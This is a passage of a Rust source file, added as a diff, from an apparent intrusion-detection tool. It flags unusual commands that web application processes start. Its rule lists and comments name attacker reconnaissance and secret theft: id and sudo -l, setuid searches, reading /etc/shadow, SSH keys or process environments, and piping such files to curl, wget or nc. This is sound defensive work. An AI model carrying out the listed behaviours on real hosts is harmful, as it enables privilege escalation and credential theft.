@@ -1,0 +1,2711 @@
+//! Applications that are their own server (Node.js, Python, Java, Go ...), and
+//! what they start.
+//!
+//! Such an application starts a few programs, and always the same ones.
+//! Somebody who can run code in it starts others. So what each of them runs is
+//! learned, and something new is reported once; a short list of things that
+//! hardly anybody but an intruder does is rated high.
+//!
+//! Which process is one is asked when it is first seen to take connections.
+//! What it does to its name or its port after that changes nothing.
+
+use super::code::{self, Given};
+use super::commands::{self, assigns, base, in_temp, is_interpreter, makes_program, Cmd, AHEAD};
+use super::told::Told;
+use super::{fresh, same_program, sends, starts, without_numbers, Memory};
+use crate::config::Config;
+use crate::detect::procs::{self, norm_name, program_name, Captured, Home};
+use crate::detect::shells::{self, versioned};
+use crate::util::{basename, clip};
+use serde::{Deserialize, Serialize};
+use std::collections::{BTreeMap, HashMap, HashSet, VecDeque};
+use std::sync::{Arc, Mutex};
+use std::time::{Duration, Instant};
+use tripvex_common::{Finding, Listener, ProcInfo, Severity};
+
+pub const RULE: &str = "proc.app_shell";
+/// The rules that ask which process is an application.
+pub const ASKED_BY: &[&str] = &[RULE];
+
+/// So long an application is only watched. Weekly jobs are in it.
+const LEARN: u64 = 7 * 86_400;
+/// Somebody at work, and not two jobs of the same day.
+const TOGETHER: Duration = Duration::from_secs(600);
+/// So many findings that are not high a day, for one application.
+const A_DAY: u32 = 3;
+const MAX_APPS: usize = 128;
+/// An application that fetches from more addresses fetches from anywhere.
+const ADDRESSES: usize = 10;
+/// So many new listeners of one user are looked into in a pass.
+const LOOKS: u32 = 16;
+/// Before this (in 2023) the clock has not been set.
+const CLOCK_SANE: u64 = 1_700_000_000;
+
+// ---------------------------------------------------------------- remembered
+
+/// The applications of this host, and what they have run.
+#[derive(Serialize, Deserialize, Default, Clone, Debug)]
+#[serde(default)]
+pub struct Known {
+    /// When each was first seen, in seconds since 1970 (0: the clock did not
+    /// say), and the last day it was.
+    apps: BTreeMap<String, (u64, u64)>,
+    ran: Told,
+    #[serde(skip)]
+    changed: bool,
+}
+
+impl Known {
+    pub fn take_changed(&mut self) -> bool {
+        std::mem::take(&mut self.changed) | std::mem::take(&mut self.ran.changed)
+    }
+
+    /// Note that this one runs. Returns what it is remembered by.
+    fn meet(&mut self, id: String, now: u64) -> String {
+        if !self.apps.contains_key(&id) && self.apps.len() >= MAX_APPS {
+            let gone = |(_, last): &(u64, u64)| now / 86_400 > last + 30;
+            self.apps.retain(|_, a| !gone(a));
+        }
+        // (No application pushes out what is known of another.)
+        let full = !self.apps.contains_key(&id) && self.apps.len() >= MAX_APPS;
+        let id = if full { "others".to_string() } else { id };
+        let seen = self.apps.entry(id.clone()).or_default();
+        let before = *seen;
+        if now >= CLOCK_SANE {
+            if seen.0 < CLOCK_SANE || seen.0 > now {
+                seen.0 = now;
+            }
+            seen.1 = now / 86_400;
+        }
+        self.changed |= *seen != before || before.0 == 0;
+        id
+    }
+
+    /// Seconds since it was first seen.
+    fn known_for(&self, id: &str, now: u64) -> u64 {
+        let since = self.apps.get(id).map_or(0, |a| a.0);
+        match since {
+            0 => 0,
+            s => now.saturating_sub(s),
+        }
+    }
+}
+
+// --------------------------------------------------- which process is one
+
+/// An application, as it was when it was first seen to take connections.
+#[derive(Debug)]
+pub struct App {
+    id: String,
+    home: Home,
+    listens_on: String,
+}
+
+/// What is asked of the host, so that the rest can be tested.
+pub struct Host<'a> {
+    pub home: &'a dyn Fn(&ProcInfo) -> Option<Home>,
+    pub listens: &'a dyn Fn(u32) -> Vec<(String, u16)>,
+    /// Can only root have put this program there?
+    pub roots: &'a dyn Fn(&ProcInfo) -> bool,
+}
+
+pub fn here<T>(f: impl FnOnce(&Host) -> T) -> T {
+    f(&Host {
+        home: &procs::system_service,
+        listens: &|pid| listens(pid),
+        roots: &|p| {
+            let file = p.exe.trim_end_matches(" (deleted)");
+            starts::whose_is(p, file) == starts::Whose::Roots
+        },
+    })
+}
+
+#[cfg(target_os = "linux")]
+use crate::detect::net::{self, listens};
+#[cfg(not(target_os = "linux"))]
+fn listens(_pid: u32) -> Vec<(String, u16)> {
+    Vec::new()
+}
+
+/// The applications of the last look: what they start has its arguments waited
+/// for.
+static WAITS: Mutex<Vec<u32>> = Mutex::new(Vec::new());
+
+#[cfg(target_os = "linux")]
+pub fn worth_a_wait(program: &str, ppid: u32) -> bool {
+    // (Java starts everything through this one. While its arguments were
+    // waited for, what it starts would be over.)
+    if program.ends_with("/jspawnhelper") {
+        return false;
+    }
+    let waits = WAITS.lock().unwrap_or_else(|e| e.into_inner());
+    waits.contains(&ppid)
+}
+
+/// Programs that run what others wrote, and serve it.
+const RUNTIMES: &[&str] = &[
+    "node",
+    "nodejs",
+    "bun",
+    "deno",
+    "java",
+    "jsvc",
+    "python",
+    "pypy",
+    "ruby",
+    "jruby",
+    "truffleruby",
+    "perl",
+    "php",
+    "dotnet",
+    "beam.smp",
+];
+/// Where distributions put their programs. What is there and listens is a
+/// daemon that others know better.
+const DISTRIBUTIONS: &[&str] = &[
+    "/usr/bin/",
+    "/usr/sbin/",
+    "/usr/lib",
+    "/bin/",
+    "/sbin/",
+    "/lib",
+    "/snap/",
+    "/nix/store/",
+    "/gnu/store/",
+];
+/// These hand out shells or run jobs: that is what they are for.
+const FOR_PEOPLE: &[&str] = &[
+    "code-server",
+    "coder",
+    "rserver",
+    "openvscode-server",
+    "jupyter",
+    "jupyter-lab",
+    "jupyter-notebook",
+    "jupyterhub",
+    "ttyd",
+    "wetty",
+    "gotty",
+    "shellinabox",
+    "cockpit-ws",
+    "miniserv",
+    "webmin",
+    "usermin",
+    "cpsrvd",
+    "directadmin",
+    "portainer",
+    "rundeck",
+    "act_runner",
+    "teleport",
+    "sshwifty",
+    "guacd",
+    "nomad",
+];
+/// So do these, or they run commands for whoever watches the host. Only where
+/// root put the program there: anybody can call theirs `sshd`.
+const DAEMONS: &[&str] = &[
+    "sshd",
+    "sshd-session",
+    "sshd-auth",
+    "dropbear",
+    "tailscaled",
+    "telnetd",
+    "in.telnetd",
+    "inetd",
+    "xinetd",
+    "nrpe",
+    "zabbix_agentd",
+    "zabbix_agent2",
+    "splunkd",
+    "k3s",
+    "kubelet",
+];
+
+fn runtime(a: &ProcInfo) -> bool {
+    let program = norm_name(program_name(&a.exe));
+    RUNTIMES.iter().any(|r| versioned(&program, r))
+}
+
+fn distributed(a: &ProcInfo) -> bool {
+    DISTRIBUTIONS.iter().any(|d| a.exe.starts_with(d))
+}
+
+/// By name, by what it is called or where it lies.
+fn for_people(a: &ProcInfo) -> bool {
+    let mut names = fresh::names(a);
+    names.extend(a.exe.split('/').map(norm_name));
+    let words = a.cmdline.split_whitespace().take(4);
+    names.extend(
+        words
+            .filter(|w| w.starts_with('/'))
+            .flat_map(|w| w.split('/').map(norm_name)),
+    );
+    names.iter().any(|n| FOR_PEOPLE.contains(&n.as_str()))
+}
+
+/// Its script, module or archive, with the first word that it was given:
+/// `uvicorn main:app`.
+fn what_it_runs(a: &ProcInfo) -> String {
+    let name = starts::name_of(a);
+    let words: Vec<&str> = a.cmdline.split_whitespace().skip(1).collect();
+    let found = match name.as_str() {
+        "java" | "jsvc" => {
+            let value = [
+                "-cp",
+                "-classpath",
+                "--class-path",
+                "-p",
+                "--module-path",
+                "--add-opens",
+            ];
+            let plain = (0..words.len()).find(|&i| {
+                !words[i].starts_with(['-', '@']) && (i == 0 || !value.contains(&words[i - 1]))
+            });
+            plain.map(|i| words[i])
+        }
+        _ => match code::given(&name, &words) {
+            Some((Given::Script(s) | Given::Module(s), _)) => Some(s),
+            _ => None,
+        },
+    };
+    let Some(what) = found else {
+        return norm_name(&a.name);
+    };
+    let after = words.iter().skip_while(|w| **w != what).skip(1);
+    let mut after = after.filter(|w| w.starts_with(|c: char| c.is_ascii_alphabetic()));
+    match after.next() {
+        Some(more) => format!("{} {}", what, more),
+        None => what.to_string(),
+    }
+}
+
+/// What an application is remembered by. It has to outlive an update, so for a
+/// unit its name is all. A container's id does not last, and the program in it
+/// stands for it.
+fn id_of(home: &Home, a: &ProcInfo, port: Option<u16>) -> String {
+    let what = || {
+        let program = same_program(&norm_name(program_name(&a.exe)));
+        format!("{} {}", program, same_program(&what_it_runs(a)))
+    };
+    let id = match home {
+        Home::Unit(unit) => match unit.rsplit_once('/') {
+            Some((guest, unit)) => format!("{}/{}", guest, without_numbers(unit)),
+            None => without_numbers(unit),
+        },
+        // (Above that they are given out at random.)
+        Home::Container(_) => {
+            let port = port.filter(|p| *p < 32768).unwrap_or(0);
+            format!("container {} {}", what(), port)
+        }
+        Home::System(guest) if guest.is_empty() => format!("host {}", what()),
+        Home::System(guest) => format!("{} {}", guest, what()),
+    };
+    // (`Told` keeps 64 characters of it.)
+    match id.chars().count() > 60 {
+        true => {
+            use sha2::{Digest, Sha256};
+            let hash = tripvex_common::hex(&Sha256::digest(id.as_bytes())[..6]);
+            format!("{}#{}", clip(&id, 40), hash)
+        }
+        false => id,
+    }
+}
+
+/// A sign that the one who looks around is an intruder, new to an application.
+struct Hint {
+    app: String,
+    sign: Sign,
+    what: String,
+    at: Instant,
+}
+
+#[derive(Default)]
+pub struct Apps {
+    /// The processes that were asked about. `None`: it is no application.
+    seen: HashMap<(u32, u64), Option<Arc<App>>>,
+    /// When to look into the containers again.
+    next: Option<Instant>,
+    hints: VecDeque<Hint>,
+}
+
+impl Apps {
+    /// Is this process an application that takes connections itself?
+    #[allow(dead_code)] // integration: cred.metadata and cred.read ask this
+    pub fn of(&self, pid: u32, start: u64) -> Option<&App> {
+        self.seen.get(&(pid, start))?.as_deref()
+    }
+
+    /// Look at who takes connections. `listeners`: those of this host's own
+    /// network; the ones in containers are added about once a minute.
+    #[cfg(target_os = "linux")]
+    pub fn look(
+        &mut self,
+        cfg: &Config,
+        known: &mut Known,
+        listeners: &[Listener],
+        all: &[ProcInfo],
+    ) {
+        const EVERY: Duration = Duration::from_secs(60);
+        let began = Instant::now();
+        let mut listeners = listeners.to_vec();
+        if self.next.is_none_or(|t| began >= t) {
+            listeners.extend(net::in_containers(began + Duration::from_secs(2)));
+            // At most a hundredth of the time goes into this.
+            self.next = Some(Instant::now() + EVERY.max(began.elapsed() * 100));
+        }
+        here(|h| self.look_at(cfg, known, &listeners, all, h, tripvex_common::now()));
+        let waits = self.seen.iter().filter(|(_, a)| a.is_some());
+        let waits = waits.map(|((pid, _), _)| *pid).take(512).collect();
+        *WAITS.lock().unwrap_or_else(|e| e.into_inner()) = waits;
+    }
+
+    #[cfg_attr(not(target_os = "linux"), allow(dead_code))]
+    fn look_at(
+        &mut self,
+        cfg: &Config,
+        known: &mut Known,
+        listeners: &[Listener],
+        all: &[ProcInfo],
+        host: &Host,
+        now: u64,
+    ) {
+        let by_pid: HashMap<u32, &ProcInfo> = all.iter().map(|p| (p.pid, p)).collect();
+        self.seen
+            .retain(|(pid, start), _| by_pid.get(pid).is_some_and(|p| p.start == *start));
+        let mut ports: BTreeMap<u32, Vec<(String, u16)>> = BTreeMap::new();
+        for l in listeners.iter().filter(|l| l.pid != 0) {
+            ports
+                .entry(l.pid)
+                .or_default()
+                .push((l.addr.clone(), l.port));
+        }
+        let mut asked: HashMap<&str, u32> = HashMap::new();
+        for (pid, on) in &ports {
+            let Some(p) = by_pid.get(pid).filter(|p| !p.exe.is_empty()) else {
+                continue;
+            };
+            if self.seen.contains_key(&(p.pid, p.start)) {
+                continue;
+            }
+            // (The others have to wait for the next pass, and only for those
+            // of the same user.)
+            let n = asked.entry(p.user.as_str()).or_default();
+            *n += 1;
+            if *n <= LOOKS {
+                self.ask(cfg, known, p, &|| on.clone(), host, now);
+            }
+        }
+        let live: HashSet<&str> = self
+            .seen
+            .values()
+            .flatten()
+            .map(|a| a.id.as_str())
+            .collect();
+        for id in live {
+            known.meet(id.to_string(), now);
+        }
+    }
+
+    /// Is it one? The answer holds for as long as the process lives, unless it
+    /// takes no connections yet.
+    fn ask(
+        &mut self,
+        cfg: &Config,
+        known: &mut Known,
+        a: &ProcInfo,
+        ports: &dyn Fn() -> Vec<(String, u16)>,
+        host: &Host,
+        now: u64,
+    ) -> Option<Arc<App>> {
+        let mut is = || {
+            if a.exe.is_empty() || procs::is_service(a, cfg).is_some() {
+                return Some(None);
+            }
+            let Some(home) = (host.home)(a) else {
+                return Some(None);
+            };
+            let own = matches!(home, Home::Container(_));
+            let outside = own || !distributed(a);
+            if !runtime(a) && !outside {
+                return Some(None);
+            }
+            // Next to an application whoever broke into it can start one under
+            // any name.
+            let near = match home {
+                Home::System(_) => None,
+                _ => self.seen.values().flatten().find(|o| o.home == home),
+            };
+            if near.is_none() && self.runs_what_it_is_told(a, host) {
+                return Some(None);
+            }
+            let mut on = ports();
+            if on.is_empty() {
+                return None;
+            }
+            on.sort_by_key(|(_, port)| *port);
+            let id = match near {
+                Some(o) => o.id.clone(),
+                None => known.meet(id_of(&home, a, on.first().map(|o| o.1)), now),
+            };
+            let address = |(ip, port): &(String, u16)| match ip.contains(':') {
+                true => format!("[{}]:{}", ip, port),
+                false => format!("{}:{}", ip, port),
+            };
+            let on: Vec<String> = on.iter().take(5).map(address).collect();
+            Some(Some(Arc::new(App {
+                id,
+                home,
+                listens_on: on.join(", "),
+            })))
+        };
+        let is = is()?;
+        self.seen.insert((a.pid, a.start), is.clone());
+        is
+    }
+
+    /// Building, installing, starting services or handing out shells is what
+    /// it is there for.
+    fn runs_what_it_is_told(&self, a: &ProcInfo, host: &Host) -> bool {
+        let program = norm_name(program_name(&a.exe));
+        fresh::builds(a)
+            || fresh::manages_packages(a)
+            || (fresh::names(a).iter()).any(|n| procs::starts_services(n, &a.exe))
+            || for_people(a)
+            || DAEMONS.contains(&program.as_str()) && (host.roots)(a)
+    }
+}
+
+// ------------------------------------------------------------- shell lines
+
+/// A word of a shell line without its quotes.
+#[derive(Default, Clone, Debug)]
+struct Word {
+    text: String,
+    /// The shell still puts something else in its place.
+    open: bool,
+    /// A backslash stands in the middle of it.
+    slash: bool,
+    any: bool,
+}
+
+#[derive(Default, Clone, Debug)]
+struct Simple {
+    /// As in `Cmd`.
+    after: &'static str,
+    words: Vec<Word>,
+    left: bool,
+}
+
+const MOST_COMMANDS: usize = 32;
+
+/// The commands of a line that a shell was given.
+fn split(line: &str) -> Vec<Simple> {
+    let mut out = Vec::new();
+    for s in parts(line) {
+        // `eval 'id; uname'`
+        let eval = s.words.first().is_some_and(|w| w.text == "eval");
+        let rest = s.words.iter().skip(1).map(|w| w.text.as_str());
+        let rest = rest.collect::<Vec<_>>().join(" ");
+        match eval && !rest.is_empty() {
+            true => out.extend(parts(&rest)),
+            false => out.push(s),
+        }
+    }
+    out.truncate(MOST_COMMANDS + 1);
+    out
+}
+
+/// (`commands_of` does not know quotes: made for configuration files, it would
+/// take the `|` in `ffmpeg -i "concat:/tmp/a.ts|/tmp/b.ts"` for a pipe.)
+fn parts(line: &str) -> Vec<Simple> {
+    fn end(out: &mut [Simple], w: &mut Word) {
+        let w = std::mem::take(w);
+        if let Some(s) = out.last_mut().filter(|_| w.any) {
+            s.words.push(w);
+        }
+    }
+    let c: Vec<char> = line.chars().take(shells::MAX_COMMAND).collect();
+    let mut out = vec![Simple::default()];
+    let mut w = Word::default();
+    let mut quote: Option<char> = None;
+    // What was open around `$(`, "`" and `(`: inside, quotes begin anew.
+    let mut around: Vec<(char, Option<char>)> = Vec::new();
+    let mut i = 0;
+    while i < c.len() && out.len() <= MOST_COMMANDS {
+        let n = c.get(i + 1).copied().unwrap_or(' ');
+        let mut sep: Option<(&'static str, usize)> = None;
+        match (quote, c[i]) {
+            (Some(q), x) if x == q => quote = None,
+            (Some('\''), x) => w.text.push(x),
+            // `$((1+2))` runs nothing.
+            (_, '$') if n == '(' && c.get(i + 2) == Some(&'(') => {
+                while i < c.len() && !(c[i] == ')' && c.get(i + 1) == Some(&')')) {
+                    w.text.push(c[i]);
+                    i += 1;
+                }
+                w.text.push_str("))");
+                w.any = true;
+                i += 1;
+            }
+            (_, '$') if n == '(' => {
+                around.push(('(', quote.take()));
+                sep = Some(("$(", 2));
+            }
+            (_, '`') => {
+                match around.pop() {
+                    Some(('`', q)) => quote = q,
+                    other => {
+                        around.extend(other);
+                        around.push(('`', quote.take()));
+                    }
+                }
+                sep = Some(("`", 1));
+            }
+            (Some(_), '\\') if matches!(n, '"' | '\\' | '$' | '`') => {
+                w.text.push(n);
+                i += 1;
+            }
+            (Some(_), x) => w.text.push(x),
+            (None, q @ ('\'' | '"')) => {
+                quote = Some(q);
+                w.any = true;
+            }
+            (None, '\\') => {
+                if n != '\n' {
+                    w.slash |= w.any && n.is_ascii_alphanumeric();
+                    w.text.push(n);
+                    w.any = true;
+                }
+                i += 1;
+            }
+            (None, '<' | '>') if n == '(' => {
+                around.push(('(', None));
+                sep = Some(("<(", 2));
+            }
+            (None, '(') => {
+                around.push(('(', None));
+                sep = Some((";", 1));
+            }
+            (None, ')') => {
+                quote = around.pop().and_then(|(_, q)| q);
+                sep = Some((";", 1));
+            }
+            (None, '&') if n == '&' => sep = Some((";", 2)),
+            (None, '|') if n == '|' => sep = Some((";", 2)),
+            // `2>&1`, `&>file`
+            (None, '&') if n == '>' || w.text.ends_with(['>', '<']) => {
+                w.text.push('&');
+                w.any = true;
+            }
+            (None, '&') => sep = Some(("&", 1)),
+            (None, '|') => sep = Some(("|", if n == '&' { 2 } else { 1 })),
+            (None, ';' | '\n') => sep = Some((";", 1)),
+            (None, x) if x.is_whitespace() => end(&mut out, &mut w),
+            (None, '#') if !w.any => {
+                while i < c.len() && c[i] != '\n' {
+                    i += 1;
+                }
+                continue;
+            }
+            (None, x) => {
+                w.open |= matches!(x, '?' | '*' | '[' | '{' | '$');
+                w.text.push(x);
+                w.any = true;
+            }
+        }
+        if let Some((after, len)) = sep {
+            // (`"$(curl ...)"`: nothing stands before it in its quotes.)
+            w.any &= !(w.text.is_empty() && matches!(after, "$(" | "`"));
+            end(&mut out, &mut w);
+            if let Some(last) = out.last_mut() {
+                last.left = after == "&";
+            }
+            out.push(Simple {
+                after,
+                ..Default::default()
+            });
+            i += len;
+            continue;
+        }
+        i += 1;
+    }
+    end(&mut out, &mut w);
+    out.retain(|s| !s.words.is_empty());
+    out
+}
+
+/// The words without redirections, and what is read through one.
+fn without_redirections<'a>(words: &[&'a str]) -> (Vec<&'a str>, Vec<&'a str>) {
+    let (mut out, mut read) = (Vec::new(), Vec::new());
+    let mut it = words.iter().copied();
+    while let Some(w) = it.next() {
+        let r = w.trim_start_matches(|c: char| c.is_ascii_digit() || c == '&');
+        if !r.starts_with(['<', '>']) {
+            out.push(w);
+            continue;
+        }
+        let file = Some(r.trim_start_matches(['<', '>', '&'])).filter(|f| !f.is_empty());
+        let file = file.or_else(|| it.next());
+        read.extend(file.filter(|_| r.starts_with('<')));
+    }
+    (out, read)
+}
+
+/// What stands after `-c` where a line starts another shell.
+fn inner(words: &[&str]) -> Option<String> {
+    let cmd = Cmd {
+        after: "",
+        words: words.to_vec(),
+        left: false,
+    };
+    let (p, args) = cmd.program()?;
+    let shell = procs::is_shell(&norm_name(base(p))) || matches!(base(p), "su" | "runuser");
+    let c = |a: &&str| a.starts_with('-') && !a.starts_with("--") && a.ends_with('c');
+    let at = args.iter().position(c).filter(|_| shell)?;
+    args.get(at + 1).map(|l| l.to_string())
+}
+
+// ------------------------------------------------------------------ signs
+
+/// How much a sign says.
+#[derive(Clone, Copy, Debug, PartialEq, Eq)]
+enum Says {
+    /// Hardly anybody but an intruder does this.
+    Enough,
+    /// Somebody looks around. Two of these are enough.
+    Looks,
+    /// An application may do it for its work. With one of `Looks` it is
+    /// enough.
+    Works,
+    /// Nothing by itself, and nothing together with others: a visitor may have
+    /// chosen the name in it.
+    Little,
+}
+
+#[derive(Clone, Copy, Debug, PartialEq, Eq)]
+struct Sign {
+    name: &'static str,
+    says: Says,
+    why: &'static str,
+}
+
+const fn sign(name: &'static str, says: Says, why: &'static str) -> Option<Sign> {
+    Some(Sign { name, says, why })
+}
+
+// integration: secrets::by_name
+/// Is this the name of a file with secrets? Not certain: only the name says it.
+fn by_name(word: &str) -> Option<&'static str> {
+    if word.contains("://") {
+        return None;
+    }
+    let name = base(word.trim_matches(['"', '\''])).to_ascii_lowercase();
+    if name.starts_with('.') && name.ends_with("_history") || name == "fish_history" {
+        return Some("history");
+    }
+    const NAMES: &[&str] = &[
+        "wp-config.php",
+        "config.inc.php",
+        "configuration.php",
+        "localsettings.php",
+        "settings.php",
+        "config.php",
+        "settings.py",
+        "local_settings.py",
+        "database.yml",
+        "secrets.yml",
+        "master.key",
+        "appsettings.json",
+        "appsettings.production.json",
+        "application.properties",
+        "application.yml",
+        "terraform.tfstate",
+    ];
+    const NOT: &[&str] = &[
+        "example", "sample", "dist", "template", "tpl", "test", "defaults",
+    ];
+    let env = name == ".env"
+        || (name.starts_with(".env.") || name.ends_with(".env"))
+            && !name.split('.').any(|part| NOT.contains(&part));
+    (env || NAMES.contains(&name.as_str())).then_some("app")
+}
+
+// integration: secrets::DISPLAYS
+/// Put what is in a file on the screen or into a pipe.
+const DISPLAYS: &[&str] = &[
+    "cat", "tac", "less", "more", "most", "bat", "view", "head", "tail", "nl", "grep", "egrep",
+    "fgrep", "rg", "ag", "ack", "awk", "gawk", "mawk", "sed", "cut", "sort", "jq", "yq", "strings",
+    "base64", "base32", "xxd", "od", "hexdump", "hd", "rev",
+];
+/// The first word these are given is what to look for or to do, and that can be
+/// what a visitor typed.
+const PATTERN_FIRST: &[&str] = &[
+    "grep", "egrep", "fgrep", "rg", "ag", "ack", "awk", "gawk", "mawk", "sed", "jq", "yq",
+];
+/// Send it, or copy it as it is.
+const SENDS: &[&str] = &["curl", "wget", "nc", "ncat", "dd", "openssl"];
+// integration: secrets (programs that use a key rather than show it)
+const USES_KEYS: &[&str] = &[
+    "ssh",
+    "scp",
+    "sftp",
+    "rsync",
+    "git",
+    "autossh",
+    "ssh-keygen",
+    "ssh-add",
+    "sshfs",
+    "rclone",
+    "ansible",
+    "ansible-playbook",
+    "sshpass",
+    "lftp",
+];
+/// Only say something, or something about the file.
+const SAYS: &[&str] = &[
+    "echo", "printf", "logger", "ls", "stat", "test", "[", "[[", "chmod", "chown", "mkdir",
+];
+
+/// The file in a word: `if=/etc/shadow`, `-d@/etc/shadow`, `file=@/etc/shadow`.
+fn file_in(word: &str) -> Option<String> {
+    let word = word.strip_prefix("file://").unwrap_or(word);
+    if word.contains("://") {
+        return None;
+    }
+    let path = match word.find('/') {
+        Some(i) if i > 0 && word.starts_with('-') || word[..i].ends_with(['=', '@']) => &word[i..],
+        _ => word,
+    };
+    let mut path = path.to_ascii_lowercase();
+    for home in ["$home/", "${home}/"] {
+        if let Some(rest) = path.strip_prefix(home) {
+            path = format!("~/{}", rest);
+        }
+    }
+    while path.contains("//") || path.contains("/./") {
+        path = path.replace("/./", "/").replace("//", "/");
+    }
+    Some(path)
+}
+
+/// Does everybody have secrets in the file of this name?
+fn holds_secrets(path: &str) -> bool {
+    // (`..`: where that leads, a visitor may have chosen.)
+    if path.contains("/../") {
+        return false;
+    }
+    let system = [
+        "/etc/shadow",
+        "/etc/shadow-",
+        "/etc/gshadow",
+        "/etc/gshadow-",
+        "/etc/sudoers",
+    ];
+    let environment = || {
+        let of = path.strip_prefix("/proc/")?.strip_suffix("/environ")?;
+        (of == "self" || of.bytes().all(|b| b.is_ascii_digit() || b == b'*')).then_some(())
+    };
+    let home = || {
+        let below = path.strip_prefix("~/").or(path.strip_prefix("/root/"));
+        below.or_else(|| path.strip_prefix("/home/")?.split_once('/').map(|(_, r)| r))
+    };
+    let at_home = |f: &str| {
+        f.starts_with(".ssh/id_") || f == ".aws/credentials" || by_name(f) == Some("history")
+    };
+    system.contains(&path)
+        || path.starts_with("/etc/sudoers.d/")
+        || environment().is_some()
+        || home().is_some_and(at_home)
+}
+
+/// The names of secret files among what a program is given.
+fn secrets(program: &str, args: &[&str], read: &[&str]) -> Option<(Sign, String)> {
+    const WHY: &str = "it reads a file with passwords or keys";
+    let shows = DISPLAYS.contains(&program);
+    let mut skip = PATTERN_FIRST.contains(&program);
+    let mut before = "";
+    let mut files = Vec::new();
+    for a in args {
+        // `curl --key x`: that one is used.
+        let key = matches!(before, "--key" | "--cert" | "-E" | "--cacert" | "--pubkey");
+        before = a;
+        if key || std::mem::take(&mut skip) && !a.starts_with('-') {
+            continue;
+        }
+        skip = PATTERN_FIRST.contains(&program) && a.starts_with('-') && files.is_empty();
+        files.extend(file_in(a));
+    }
+    let known = |f: &String| holds_secrets(f).then(|| f.clone());
+    if let Some(f) = read
+        .iter()
+        .filter_map(|f| file_in(f))
+        .find(|f| holds_secrets(f))
+    {
+        return Some((sign("secrets", Says::Enough, WHY)?, f));
+    }
+    if USES_KEYS.contains(&program) || SAYS.contains(&program) {
+        return None;
+    }
+    if shows || SENDS.contains(&program) {
+        if let Some(f) = files.iter().find_map(known) {
+            return Some((sign("secrets", Says::Enough, WHY)?, f));
+        }
+    }
+    let tail = |f: &str| {
+        let system = ["/etc/shadow", "/etc/gshadow", "/etc/sudoers"];
+        let at_home = ["/.ssh/id_", "/.aws/credentials"];
+        system.iter().any(|s| f.ends_with(s)) || at_home.iter().any(|s| f.contains(s))
+    };
+    let named = |f: &&String| holds_secrets(f) || shows && (by_name(f).is_some() || tail(f));
+    let f = files.iter().find(named)?;
+    let why = "it is given a file that by its name holds passwords or keys. A visitor can choose such a name for what they upload";
+    Some((sign("secret_name", Says::Little, why)?, f.clone()))
+}
+
+/// Does this look for programs that run as root (`-perm -4000`), or for what
+/// anybody can write to?
+fn searches(args: &[&str]) -> Option<Sign> {
+    let from = args.iter().take_while(|a| !a.starts_with(['-', '!', '(']));
+    let wide = from.clone().any(|d| {
+        let d = d.trim_end_matches('/');
+        ["", "/etc", "/usr", "/home"].contains(&d)
+    });
+    let perm = args.windows(2).find(|w| w[0] == "-perm").map(|w| w[1]);
+    let as_root = perm.is_some_and(|m| {
+        let bits = m.trim_start_matches(['-', '/', '+']);
+        let digits = bits.len() == 4 && bits.bytes().all(|b| b.is_ascii_digit());
+        let set = digits && matches!(bits.as_bytes()[0], b'2' | b'4' | b'6')
+            || ["u=s", "g=s", "u+s", "g+s"]
+                .iter()
+                .any(|s| bits.contains(s));
+        // (`! -perm 2775`: a shared folder is put in order.)
+        set && (wide || bits.len() != m.len())
+    });
+    if as_root {
+        let why = "it searches the disk for programs that run as root";
+        return sign("setuid", Says::Enough, why);
+    }
+    let writable = perm.is_some() || args.iter().any(|a| matches!(*a, "-writable" | "-nouser"));
+    if writable && wide {
+        let why = "it searches the system by permissions, which is how files that anybody can change are found";
+        return sign("search", Says::Looks, why);
+    }
+    None
+}
+
+/// Is it kept from sight which program this is? (`/???/c?t`, `who\ami`)
+fn hides(p: &Word) -> bool {
+    let t = p.text.as_str();
+    if p.slash {
+        return true;
+    }
+    if !p.open {
+        return false;
+    }
+    if t.starts_with('{') {
+        return t.contains(',');
+    }
+    let Some((dir, file)) = t.rsplit_once('/').filter(|_| t.starts_with('/')) else {
+        return false;
+    };
+    // (/usr/lib/postgresql/*/bin/pg_dump, /opt/jdk*/bin/java)
+    let letters = |c: &str| c.contains(['?', '[']) || c.trim_end_matches('*').contains('*');
+    file.contains(['?', '*', '[']) || dir.split('/').any(letters)
+}
+
+/// What one command shows, and in few words which one it was. `words`: with
+/// the program, in lower case.
+fn sign_of(words: &[&str]) -> Option<(Sign, String)> {
+    let (words, read) = without_redirections(words);
+    let own = &words[words.iter().position(|w| !assigns(w)).unwrap_or(0)..];
+    let first = base(own.first().copied().unwrap_or(""));
+    let rest = own.get(1..).unwrap_or_default();
+    let plain = |s: Option<Sign>, name: &str| s.map(|s| (s, name.to_string()));
+    let options = || rest.iter().take_while(|a| a.starts_with('-'));
+    if matches!(first, "sudo" | "doas")
+        && options().any(|a| matches!(*a, "-l" | "-ll" | "--list" | "-i" | "-s"))
+    {
+        let why = "it asks what it may do as root, or becomes root";
+        return plain(sign("root", Says::Enough, why), first);
+    }
+    if matches!(first, "env" | "printenv") && rest.is_empty() {
+        let why = "it lists its environment, which is where many applications keep their keys";
+        return plain(sign("environment", Says::Looks, why), first);
+    }
+    let cmd = Cmd {
+        after: "",
+        words: words.clone(),
+        left: false,
+    };
+    let Some((p, args)) = cmd.program() else {
+        return secrets("", &[], &read);
+    };
+    let p = base(p);
+    let gives = |o: &[&str]| args.iter().any(|a| o.contains(a));
+    let found = match p {
+        "id" if args.is_empty() => {
+            let why = "it asks which account it runs as, the usual proof that a break-in worked";
+            sign("id", Says::Enough, why)
+        }
+        "whoami" => sign("whoami", Says::Looks, "it asks which account it runs as"),
+        "su" if !args.iter().any(|a| {
+            a.starts_with("--c") || a.starts_with('-') && !a.starts_with("--") && a.contains('c')
+        }) =>
+        {
+            let why = "it asks what it may do as root, or becomes root";
+            sign("root", Says::Enough, why)
+        }
+        "capsh" | "getcap" => {
+            let why = "it looks for special rights that it, or a program, may have";
+            sign("capabilities", Says::Enough, why)
+        }
+        "nsenter" => {
+            let why = "it goes into other containers, or out of its own";
+            sign("container", Says::Enough, why)
+        }
+        "crontab" => sign(
+            "cron",
+            Says::Looks,
+            "it looks at scheduled jobs, or changes them",
+        ),
+        "find" => searches(args),
+        "cat" | "head" | "tail" | "less" | "more" | "strings" | "base64"
+            if args
+                .iter()
+                .filter_map(|a| file_in(a))
+                .any(|f| f == "/etc/passwd") =>
+        {
+            sign("accounts", Says::Looks, "it reads the list of accounts")
+        }
+        // (The text in quotes can be anything: the code is what counts.)
+        _ if is_interpreter(p) && gives(&["-c", "-e", "-r"]) => {
+            let at = args.iter().position(|a| ["-c", "-e", "-r"].contains(a));
+            let code = at
+                .and_then(|i| args.get(i + 1))
+                .filter(|c| c.contains("socket"));
